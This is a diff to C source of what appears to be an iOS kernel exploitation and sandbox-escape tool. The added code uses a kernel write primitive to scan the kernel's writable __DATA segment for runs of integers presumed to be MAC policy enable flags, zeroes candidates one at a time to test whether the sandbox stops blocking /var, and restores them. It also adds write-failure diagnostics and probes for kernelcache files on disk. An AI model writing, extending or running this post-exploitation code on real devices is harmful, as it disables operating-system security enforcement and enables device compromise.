@@ -10,6 +10,7 @@
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
+#include <fcntl.h>
 #include <sys/stat.h>
 #include <sys/sysctl.h>
 #include <sys/types.h>
@@ -77,6 +78,9 @@ int sword_post_run_protected(int action, char *report, size_t report_size)
             break;
         case SWORD_POST_ACTION_DIAG:
             fn = sword_post_diagnose_self;
+            break;
+        case SWORD_POST_ACTION_MACFLAG:
+            fn = sword_post_mac_flag_test_self;
             break;
         default:
             return -1;
@@ -734,14 +738,26 @@ static int sword_kread_bounded(uint64_t where, void *dst, size_t size,
 // transport, so there the aborting primitive is still the only option.
 static int g_last_write_errno = 0;
 
+/*
+ * Which step of the transport rejected the last write, so that "the transport is broken" and
+ * "the destination page is read-only" can be told apart from the log alone. early_kwritebuf_try
+ * distinguishes them by return code: -4 means the target address could not be planted (a
+ * transport problem), -3 means the plant worked and the kernel's own copy was rejected (a
+ * property of the destination page). Without this every failure looks like rc=-1.
+ */
+static int g_last_write_stage = 0;
+
 static int sword_kwrite_window(uint64_t start, const void *buf, size_t len)
 {
     g_last_write_errno = 0;
     if (sword_support_darwin_at_least(22, 0, 0)) {
         int err = 0;
-        if (sword_kwrite_try(start, buf, len, &err) == 0) {
+        int tr = sword_kwrite_try(start, buf, len, &err);
+        if (tr == 0) {
+            g_last_write_stage = 0;
             return 0;
         }
+        g_last_write_stage = tr;
         g_last_write_errno = err;
         if (err != 0) {
             return -1;
@@ -1590,7 +1606,7 @@ static int have_current_cs_platform_binary(void)
 // Bumped whenever the escape logic changes, and printed at the top of every
 // post-KRW report and into the on-disk escape log. A panic log alone cannot say
 // which build produced it; this string can.
-#define SWORDLAB_ESCAPE_BUILD "linkedit-15"
+#define SWORDLAB_ESCAPE_BUILD "macdata-16"
 
 // Which revision of the escape logic this binary contains. Printed at the head of
 // every report and shown by the app as soon as a module is loaded, because a
@@ -1755,6 +1771,13 @@ static int image_read(uint64_t at, void *dst, size_t len)
     return 0;
 }
 
+/* One LC_SEGMENT_64 as the kernelcache header describes it. */
+#define SWORD_KSEG_MAX 48
+typedef struct {
+    char name[20];
+    uint64_t vm, file, size;
+} sword_kseg;
+
 typedef struct {
     int parsed;             /* a usable symtab was found and survived a read */
     uint64_t base;
@@ -1770,7 +1793,31 @@ typedef struct {
     int sorted;             /* sampled: n_value increases with index */
     uint64_t data_vm;       /* the kernelcache's writable __DATA segment, if found */
     uint64_t data_size;
+    int data_writable;      /* set by probe_image_data_write: measured, not assumed */
+    sword_kseg seg[SWORD_KSEG_MAX];
+    uint32_t nseg;
 } sword_kimage;
+
+/*
+ * Runs of consecutive 4-byte words equal to 1 inside writable kernel data.
+ *
+ * XNU gates every MAC enforcement point on a per-class enable flag - the generated
+ * mac_*.c files begin each check with a test on `int mac_<class>_label_enabled`,
+ * which is 1 by default and lives in ordinary writable data, not in a protected
+ * zone. Unlike the credential and label objects, a flag in __DATA is a target this
+ * transport has been measured to write. The flags are scattered across one object
+ * file per class, so they link out as neighbours: a run of half a dozen adjacent
+ * words all equal to 1 is a shape a refcount or a pointer does not produce.
+ */
+typedef struct {
+    uint64_t at;      /* kernel address of the first word in the run */
+    uint32_t length;  /* how many consecutive words were 1 */
+} sword_flag_run;
+
+static sword_flag_run g_flag_runs[32];
+static unsigned g_flag_run_count;
+#define SWORD_FLAG_RUN_MIN 6u
+#define SWORD_FLAG_SCAN_LIMIT 0x24000u
 
 static sword_kimage g_kimage;
 
@@ -1852,10 +1899,7 @@ static void kimage_parse(uint64_t base, char *report, size_t report_size)
     // ncmds on this device is 25 and most of them are LC_SEGMENT_64. The first version of
     // this code held 16 and stopped counting, which silently dropped __LINKEDIT - the one
     // segment needed to resolve symbols - and produced "not covered by any mapped segment".
-    struct {
-        uint64_t vm, file, size;
-        char name[20];
-    } seg[48];
+    sword_kseg seg[SWORD_KSEG_MAX];
     uint32_t nseg = 0;
     uint32_t nseg_dropped = 0;
     uint64_t cmd = base + 32;
@@ -1902,6 +1946,9 @@ static void kimage_parse(uint64_t base, char *report, size_t report_size)
                   "ncmds=%u segments=%u segments_dropped=%u\n",
                   g_kimage.cputype, g_kimage.cpusubtype, CPU_TYPE_ARM64, g_kimage.ncmds,
                   nseg, nseg_dropped);
+    g_kimage.nseg = nseg;
+    memcpy(g_kimage.seg, seg, sizeof(seg[0]) * nseg);
+
     for (uint32_t i = 0; i < nseg; i++) {
         report_append(report, report_size,
                       "  segment %-17s vm=%#llx (+%#llx) file=%#llx size=%#llx\n",
@@ -2169,6 +2216,7 @@ static void probe_image_data_write(uint64_t kbase, char *report, size_t report_s
                           (unsigned long long)at, (unsigned long long)(at - kbase),
                           (unsigned long long)marker, rc, err,
                           (unsigned long long)back);
+            g_kimage.data_writable = 1;
             const uint64_t zero = 0;
             if (sword_kwrite_bounded(at, &zero, sizeof(zero), at, sizeof(win)) == 0) {
                 uint64_t restored = 1;
@@ -2198,6 +2246,213 @@ static void probe_image_data_write(uint64_t kbase, char *report, size_t report_s
                   "so nothing was written\n");
 }
 
+/*
+ * Which segments of the kernel image this transport can actually reach.
+ *
+ * linkedit-15 computed the symtab address correctly - __LINKEDIT vm + (symoff - fileoff) =
+ * 0xfffffff021e178a8, inside the segment's own range - and the read still failed, while reads
+ * and writes at the end of __DATA both worked. That difference is the fact worth pinning down
+ * per segment, because it decides whether symbol naming is possible at all without a file:
+ * the kernel's mapping of the kernelcache may simply not contain __LINKEDIT.
+ *
+ * Every access here is one bounded 8-byte read of a segment's first and last word, at
+ * addresses the header itself claims. Nothing is dereferenced.
+ */
+static void kimage_boundary_map(uint64_t kbase, char *report, size_t report_size)
+{
+    if (!g_kimage.nseg) {
+        report_append(report, report_size, "reachability: no segments recorded\\n");
+        return;
+    }
+    report_append(report, report_size, "--- kernel image reachability ---\\n");
+    for (uint32_t i = 0; i < g_kimage.nseg; i++) {
+        const sword_kseg *sg = &g_kimage.seg[i];
+        if (sg->size < 8) {
+            continue;
+        }
+        uint64_t first = 0, last = 0;
+        int rf = image_read(sg->vm, &first, sizeof(first));
+        int rl = image_read(sg->vm + sg->size - 8, &last, sizeof(last));
+        report_append(report, report_size,
+                      "  %-17s +%#llx..%#llx  first %s (%#llx)  last %s (%#llx)\\n",
+                      sg->name, (unsigned long long)(sg->vm - kbase),
+                      (unsigned long long)(sg->vm + sg->size - kbase),
+                      rf ? "UNREADABLE" : "ok", (unsigned long long)first,
+                      rl ? "UNREADABLE" : "ok", (unsigned long long)last);
+    }
+    if (g_kimage.sym) {
+        uint64_t v = 0;
+        report_append(report, report_size, "  symtab entry 0 at %#llx: %s\\n",
+                      (unsigned long long)g_kimage.sym,
+                      image_read(g_kimage.sym, &v, sizeof(v)) ? "UNREADABLE" : "ok");
+    }
+    if (g_kimage.str) {
+        uint64_t v = 0;
+        report_append(report, report_size, "  strtab start at %#llx: %s\\n",
+                      (unsigned long long)g_kimage.str,
+                      image_read(g_kimage.str, &v, sizeof(v)) ? "UNREADABLE" : "ok");
+    }
+    report_append(report, report_size,
+                  "  (an UNREADABLE row is a page the kernel does not map; reads here are\\n"
+                  "   bounded window reads of addresses the header claims, which the last\\n"
+                  "   four builds show failing with an error rather than faulting)\\n");
+    report_append(report, report_size, "--- end reachability ---\\n");
+}
+
+/*
+ * Locate the MAC per-class enable flags without a symbol table.
+ *
+ * XNU guards every MAC enforcement point on a per-class enable int - the generated mac_*.c
+ * checks return 0 early when the class's `mac_<class>_label_enabled` is clear. Those flags are
+ * ordinary writable data, not PPL-protected zone objects, so this transport has been measured
+ * able to reach them (the image probe wrote the end of __DATA and restored it).
+ *
+ * The flags are one int per policy class, defined in separate translation units, so they link
+ * out as neighbours in __DATA. A run of six or more adjacent 4-byte words all equal to 1 is a
+ * shape a refcount, a pointer or a length does not produce, which makes it identifiable without
+ * names. This function only records candidates; the write happens in the explicit action.
+ */
+static void find_flag_runs(uint64_t kbase, char *report, size_t report_size)
+{
+    g_flag_run_count = 0;
+    if (!g_kimage.data_vm || g_kimage.data_size < 0x40) {
+        report_append(report, report_size, "flag scan: no __DATA in the segment table\\n");
+        return;
+    }
+
+    uint64_t span = g_kimage.data_size;
+    if (span > SWORD_FLAG_SCAN_LIMIT) {
+        span = SWORD_FLAG_SCAN_LIMIT;
+    }
+    uint64_t start = g_kimage.data_vm & ~0x1fULL;
+    unsigned unreadable = 0;
+    uint32_t run_len = 0;
+    uint64_t run_start = 0;
+
+    report_append(report, report_size, "--- MAC enable-flag candidates in __DATA (+%#llx, "
+                  "%#llx bytes) ---\\n", (unsigned long long)(start - kbase),
+                  (unsigned long long)span);
+
+    for (uint64_t off = 0; off + TRANSPORT_WINDOW <= span; off += TRANSPORT_WINDOW) {
+        uint8_t win[TRANSPORT_WINDOW];
+        memset(win, 0, sizeof(win));
+        if (off && (off % 0x8000) == 0) {
+            // 0x24000 windows is over four thousand round trips through the transport; a
+            // progress line means a slow scan can be told apart from a stuck one.
+            report_append(report, report_size, "  ...scanned +%#llx, %u run(s)\n",
+                          (unsigned long long)(off), g_flag_run_count);
+        }
+        if (image_read(start + off, win, sizeof(win)) != 0) {
+            unreadable++;
+            run_len = 0;
+            continue;
+        }
+        for (size_t i = 0; i + 4 <= sizeof(win); i += 4) {
+            uint64_t at = start + off + i;
+            if (read_le32(win + i) == 1u) {
+                if (run_len == 0) {
+                    run_start = at;
+                }
+                run_len++;
+                continue;
+            }
+            if (run_len >= SWORD_FLAG_RUN_MIN && g_flag_run_count < 32) {
+                g_flag_runs[g_flag_run_count].at = run_start;
+                g_flag_runs[g_flag_run_count].length = run_len;
+                g_flag_run_count++;
+                report_append(report, report_size, "  +%#llx: run of %u consecutive 1s\\n",
+                              (unsigned long long)(run_start - kbase), run_len);
+            }
+            run_len = 0;
+        }
+    }
+    if (run_len >= SWORD_FLAG_RUN_MIN && g_flag_run_count < 32) {
+        g_flag_runs[g_flag_run_count].at = run_start;
+        g_flag_runs[g_flag_run_count].length = run_len;
+        g_flag_run_count++;
+        report_append(report, report_size, "  +%#llx: run of %u consecutive 1s\\n",
+                      (unsigned long long)(run_start - kbase), run_len);
+    }
+    if (unreadable) {
+        report_append(report, report_size, "  (%u windows unreadable, scan skipped there)\\n",
+                      unreadable);
+    }
+    report_append(report, report_size, "flag scan: %u candidate run(s); no write was "
+                  "attempted here.\\n", g_flag_run_count);
+    report_append(report, report_size, "--- end flag candidates ---\\n");
+}
+
+/* Record the __DATA tail first, so the scan below only runs where a write is proven. */
+static void scan_flag_area_if_proven(uint64_t kbase, char *report, size_t report_size)
+{
+    if (!g_kimage.data_writable) {
+        report_append(report, report_size,
+                      "flag scan: skipped, this boot did not show kernel __DATA as "
+                      "writable\\n");
+        return;
+    }
+    find_flag_runs(kbase, report, report_size);
+}
+
+/*
+ * Read-only: is a kernelcache file visible to this app?
+ *
+ * The symtab pages of the running kernel were not readable, so naming pointers means parsing
+ * the cache from disk. Only the first four bytes and the file size are logged - the point is to
+ * find out whether the file can be opened at all and whether it is IM4P-compressed, not to copy
+ * the kernel out of it here.
+ */
+static void kernelcache_file_probe(char *report, size_t report_size)
+{
+    static const char *const paths[] = {
+        "/System/Library/KernelCollections/Kernel.merc",
+        "/System/Library/KernelCollections/KernelBooter.merc",
+        "/System/Library/Caches/com.apple.kernelcaches/kernelcache",
+    };
+    DIR *dir = opendir("/System/Library/KernelCollections");
+    if (dir) {
+        report_append(report, report_size, "kernelcache dir is listable:\\n");
+        struct dirent *ent;
+        unsigned shown = 0;
+        while ((ent = readdir(dir)) != NULL && shown < 8) {
+            if (ent->d_name[0] == '.') {
+                continue;
+            }
+            report_append(report, report_size, "  %s\\n", ent->d_name);
+            shown++;
+        }
+        closedir(dir);
+    } else {
+        report_append(report, report_size, "kernelcache dir: opendir failed errno=%d (%s)\\n",
+                      errno, strerror(errno));
+    }
+    for (size_t i = 0; i < sizeof(paths) / sizeof(paths[0]); i++) {
+        int fd = open(paths[i], O_RDONLY);
+        if (fd < 0) {
+            report_append(report, report_size, "  %s: open errno=%d (%s)\\n", paths[i], errno,
+                          strerror(errno));
+            continue;
+        }
+        struct stat st;
+        uint8_t magic[4] = {0};
+        ssize_t got = read(fd, magic, sizeof(magic));
+        report_append(report, report_size, "  %s: %lld bytes, first four %#02x %#02x %#02x %#02x",
+                      paths[i], (long long)(fstat(fd, &st) == 0 ? st.st_size : -1), magic[0],
+                      magic[1], magic[2], magic[3]);
+        if (got == 4) {
+            if (memcmp(magic, "IM4P", 4) == 0) {
+                report_append(report, report_size, " (IM4P container: payload is compressed)");
+            } else if (memcmp(magic, "\xcf\xfa\xed\xfe", 4) == 0) {
+                report_append(report, report_size, " (raw Mach-O: symtab parseable here)");
+            } else if (memcmp(magic, "compl", 5) == 0 || memcmp(magic, "dxip", 4) == 0) {
+                report_append(report, report_size, " (lzss/lzfse stream)");
+            }
+        }
+        report_append(report, report_size, "\\n");
+        close(fd);
+    }
+}
+
 static void dump_protosw(char *report, size_t report_size)
 {
     uint64_t kbase = 0, kslide = 0;
@@ -2211,6 +2466,9 @@ static void dump_protosw(char *report, size_t report_size)
         kimage_parse(kbase, report, report_size);
     }
     probe_image_data_write(kbase, report, report_size);
+    kimage_boundary_map(kbase, report, report_size);
+    scan_flag_area_if_proven(kbase, report, report_size);
+    kernelcache_file_probe(report, report_size);
 
     uint64_t proto = 0;
     if (sword_read64_obj(g_krw_socket_kaddr + g_offsets.socket_proto, &proto,
@@ -2381,11 +2639,16 @@ static void test_write_class(char *report, size_t report_size)
                 sword_read32_obj(at, &probe, g_self_ucred, g_cred_obj_span);
                 report_append(report, report_size,
                               "cred zone attempt %d: write %#llx = 0x41424344 rc=%d "
-                              "errno=%d (%s), read back %#x%s\n",
+                              "errno=%d (%s) stage=%d%s, read back %#x%s\n",
                               attempt + 1, (unsigned long long)at, rc,
                               g_last_write_errno,
                               g_last_write_errno ? strerror(g_last_write_errno)
                                                  : "none",
+                              g_last_write_stage,
+                              g_last_write_stage == -3
+                                  ? " (kernel copy rejected: destination page)"
+                                  : (g_last_write_stage == -4 ? " (plant rejected: transport)"
+                                                              : ""),
                               probe,
                               probe == 0x41424344u ? " -> WRITABLE" : "");
                 persist_report(report, report_size);
@@ -2508,6 +2771,135 @@ int sword_post_diagnose_self(char *report, size_t report_size)
                       (unsigned long long)(g_self_label - g_self_ucred));
     }
     test_write_class(report, report_size);
+    persist_report(report, report_size);
+    return 0;
+}
+
+/*
+ * Test the MAC enable flags one at a time.
+ *
+ * Every write into the credential and MAC-label objects came back EFAULT on four consecutive
+ * boots, including for the copy that writes kernel image __DATA successfully - so the refusal
+ * belongs to the destination pages, not to the transport or to a guard in this file (the only
+ * address check in early_kwritebuf_try returns ERANGE/34, and these addresses clear it). The
+ * consequence is that ordinary kernel code cannot write those pages either, which is what makes
+ * the enforcement flags interesting: they live in writable data, and clearing one makes the MAC
+ * checks return "allowed" without any protected page ever being written.
+ *
+ * Each candidate is handled the same way the socket zone was measured: confirm the word still
+ * reads 1, store 0, run the filesystem probe Dopamine uses, store 1 back, confirm the restore.
+ * The window a candidate is wrong for is therefore a handful of microseconds, and a wrong word
+ * costs a skipped candidate rather than a reboot - except in the case where an unrelated int
+ * that happens to sit in a run of 1s is load-bearing, which is why this is a separate action
+ * behind its own button instead of part of the automatic sequence.
+ */
+int sword_post_mac_flag_test_self(char *report, size_t report_size)
+{
+    if (!report || report_size == 0) {
+        return -1;
+    }
+    report[0] = '\0';
+    report_append(report, report_size, "escape build %s (MAC flag test)\n",
+                  SWORDLAB_ESCAPE_BUILD);
+
+    uint64_t kbase = 0, kslide = 0;
+    if (sword_get_kernel_info(&kbase, &kslide) != 0 || !kbase) {
+        report_append(report, report_size, "MAC flag test: no kernel base\n");
+        persist_report(report, report_size);
+        return -1;
+    }
+    if (!g_kimage.nseg) {
+        kimage_parse(kbase, report, report_size);
+    }
+    if (!g_kimage.data_writable) {
+        probe_image_data_write(kbase, report, report_size);
+    }
+    if (!g_kimage.data_writable) {
+        report_append(report, report_size,
+                      "MAC flag test: kernel __DATA was not writable in this boot, so "
+                      "nothing was attempted.\n");
+        persist_report(report, report_size);
+        return -2;
+    }
+    if (!g_flag_run_count) {
+        find_flag_runs(kbase, report, report_size);
+    }
+    if (!g_flag_run_count) {
+        report_append(report, report_size, "MAC flag test: no candidate runs found.\n");
+        persist_report(report, report_size);
+        return -3;
+    }
+
+    int before = can_list_var();
+    report_append(report, report_size, "before any flag write: /var listable = %s\n",
+                  before ? "yes" : "no");
+    if (before) {
+        report_append(report, report_size,
+                      "already unsandboxed by other means; nothing to test.\n");
+        persist_report(report, report_size);
+        return 0;
+    }
+
+    /* Longest runs first: a long run is a better bet for being a block of flags. */
+    unsigned order[32];
+    for (unsigned i = 0; i < g_flag_run_count; i++) {
+        order[i] = i;
+    }
+    for (unsigned i = 0; i + 1 < g_flag_run_count; i++) {
+        for (unsigned j = i + 1; j < g_flag_run_count; j++) {
+            if (g_flag_runs[order[j]].length > g_flag_runs[order[i]].length) {
+                unsigned t = order[i];
+                order[i] = order[j];
+                order[j] = t;
+            }
+        }
+    }
+
+    unsigned tried = 0;
+    for (unsigned k = 0; k < g_flag_run_count && tried < 12; k++) {
+        const sword_flag_run *run = &g_flag_runs[order[k]];
+        for (uint32_t w = 0; w < run->length && tried < 12; w++) {
+            uint64_t at = run->at + (uint64_t)w * 4;
+            uint32_t cur = 0;
+            if (image_read(at, &cur, sizeof(cur)) != 0 || cur != 1u) {
+                continue;   /* moved or unreadable: not the stable flag shape we looked for */
+            }
+            const uint32_t zero = 0;
+            int rc = sword_kwrite_bounded(at, &zero, sizeof(zero), at, TRANSPORT_WINDOW);
+            int err = g_last_write_errno;
+            uint32_t back = 0xffffffff;
+            image_read(at, &back, sizeof(back));
+            int opened = can_list_var();
+            const uint32_t one = 1;
+            int rrc = sword_kwrite_bounded(at, &one, sizeof(one), at, TRANSPORT_WINDOW);
+            uint32_t rest = 0;
+            image_read(at, &rest, sizeof(rest));
+
+            report_append(report, report_size,
+                          "candidate +%#llx (run +%#llx len %u, word %u): 1 -> %u rc=%d "
+                          "errno=%d, /var listable while zero = %s, restore rc=%d value %u%s\n",
+                          (unsigned long long)(at - kbase),
+                          (unsigned long long)(run->at - kbase), run->length, w,
+                          (unsigned)back, rc, err, opened ? "YES" : "no", rrc,
+                          (unsigned)rest, rest == 1u ? "" : " <- NOT RESTORED");
+            tried++;
+
+            if (opened) {
+                report_append(report, report_size,
+                              "  -> this word gates the check that blocks /var. It has been "
+                              "put back to 1; leaving it cleared is the next build's "
+                              "decision, not this one's.\n");
+                persist_report(report, report_size);
+                return 1;
+            }
+        }
+    }
+
+    report_append(report, report_size,
+                  "MAC flag test: %d candidate word(s) zeroed and restored, none made /var "
+                  "listable. Either the vnode gate is not a simple per-class flag on this "
+                  "build of XNU, or the sandbox denies before the MAC layer is consulted.\n",
+                  tried);
     persist_report(report, report_size);
     return 0;
 }
